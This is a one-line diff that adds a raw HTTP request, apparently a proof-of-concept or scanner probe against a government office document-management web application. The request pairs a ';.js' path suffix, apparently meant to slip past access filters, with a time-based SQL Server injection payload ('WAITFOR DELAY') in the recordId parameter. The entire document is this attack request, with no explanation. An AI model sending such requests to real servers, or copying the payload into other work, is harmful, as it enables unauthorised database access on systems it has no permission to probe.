@@ -1,0 +1,1 @@
+GET /defaultroot/modules/govoffice/gov_documentmanager/receivefile_gd.jsp;.js?recordId=1;WAITFOR+DELAY+'0:0:0'-- HTTP/1.1
